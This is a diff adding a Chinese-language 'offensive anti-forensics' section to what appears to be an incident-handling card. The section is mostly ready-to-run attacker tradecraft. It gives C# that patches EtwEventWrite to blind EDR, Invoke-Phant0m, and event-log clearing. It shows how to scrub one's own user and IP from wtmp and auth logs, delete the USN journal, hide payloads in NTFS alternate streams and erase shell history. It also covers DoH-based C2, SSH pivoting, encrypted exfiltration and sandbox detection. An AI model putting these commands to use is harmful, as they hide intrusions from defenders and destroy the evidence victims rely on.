@@ -121,6 +121,59 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\Amca
 | 网络侧 | 防火墙 · IDS · 代理 · DNS | 不可处理 | — | 全部在外部 |
 | 账号 | 影子账户 · `authorized_keys` · 新增用户 | 各卡的删除命令 | `net user` · `grep -rn AAAA ~ --include=authorized_keys` | 快照/备份 |
 | 持久化 | cron · timer · 服务 · schtasks · WMI | 各卡的删除命令 | 各卡的复核命令 | 备份/镜像 |
+### 补充：offensive-anti-forensics 的可执行细节
+
+**ETW 这层本卡没覆盖**（只清日志不堵遥测，EDR 照样有）：
+
+```csharp
+// 当前进程内把 ntdll!EtwEventWrite 首字节改成 0xC3 (RET)，本进程事件不再上报
+IntPtr etw = GetProcAddress(GetModuleHandle("ntdll.dll"), "EtwEventWrite");
+VirtualProtect(etw, (UIntPtr)1, 0x40, out uint old);
+Marshal.WriteByte(etw, 0xC3);
+VirtualProtect(etw, (UIntPtr)1, old, out _);
+```
+```powershell
+Import-Module .\Invoke-Phant0m.ps1; Invoke-Phant0m    # 杀掉事件日志服务线程：服务在跑、事件不写
+```
+
+**选择性删事件在 Windows 上做不到**：原生 API 不支持按时间窗删除，只有「清空 + 重写」或第三方工具；所以要么整卷清（留 1102），要么按 IP/时间在**文本日志**上做外科手术（Linux 侧才是这招的主场）。
+
+**先导出再清**（自己的操作记录留一份，交报告时对时间线用）：
+
+```cmd
+wevtutil epl Security C:\Windows\Temp\sec_backup.evtx
+wevtutil cl Security
+```
+
+**Linux 二进制登录记录要原地改，不要 truncate**（`last` 突然空掉本身就是信号）：
+
+```bash
+utmpdump /var/log/wtmp > /tmp/w.txt && grep -v '<YOUR_USER>' /tmp/w.txt > /tmp/w2.txt \
+  && utmpdump -r < /tmp/w2.txt > /var/log/wtmp && rm -f /tmp/w.txt /tmp/w2.txt
+# 轮转日志里的压缩副本也要过一遍
+for f in /var/log/auth.log.*; do case "$f" in *.gz) gunzip -k "$f"; sed -i '/<YOUR_IP>/d' "${f%.gz}"; gzip -f "${f%.gz}";; esac; done
+```
+
+- `truncate -s 0 /var/log/syslog` 比 `rm` 好：inode 保留、不触发「文件缺失」告警。
+- `journalctl --flush --rotate && journalctl --vacuum-time=1s`；想保留近期良性条目就 `--vacuum-size=10M`。
+
+**NTFS 侧还有两个藏身/骗证点**：
+
+```cmd
+type payload.exe > C:\Users\Public\Documents\readme.txt:payload.exe     :: ADS 藏载荷
+dir /r C:\Users\Public\Documents\readme.txt
+fsutil usn readjournal C: csv > usn.csv & findstr /i "<NAME>" usn.csv   :: 先看它记了什么
+fsutil usn deletejournal /d C:                                          :: 再删（/n 是不再新建）
+```
+
+MFT 条目在未被覆盖前一直在：写大文件把卷填一遍可迫使条目复用（`filler.bin` 循环写直到出错）。
+
+**内存与服务身份痕迹**：`ssh-add -D` 清 agent 里的私钥；`exec bash --norc --noprofile` 换一个干净进程甩掉 `HISTFILE`/环境里的操作痕迹；PowerShell 用 `Set-PSReadlineOption -HistorySaveStyle SaveNothing` 断掉后续记录。
+
+**网络侧（本卡 §3 之外）**：C2 解析走 DoH（`https://cloudflare-dns.com/dns-query`）规避 DNS 日志；横向用 `ssh -D 9050 -f -N pivot@<HOST>` + `proxychains`；外带前先 `openssl enc -aes-256-cbc -pbkdf2` 再 POST，避免流量侧特征匹配。
+
+**反 VM/沙箱自检**（在你自己的分析环境里先过一遍，别把「样本在沙箱」当「目标无 EDR」）：内存 <2 GB、核数 <2、磁盘 <60 GB、开机 <5 分钟、`Documents` 里文件 <3、`vmtoolsd`/`vboxservice` 进程、`Manufacturer/Model` 含 vmware/virtual/xen —— 任一命中即按沙箱处理。
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
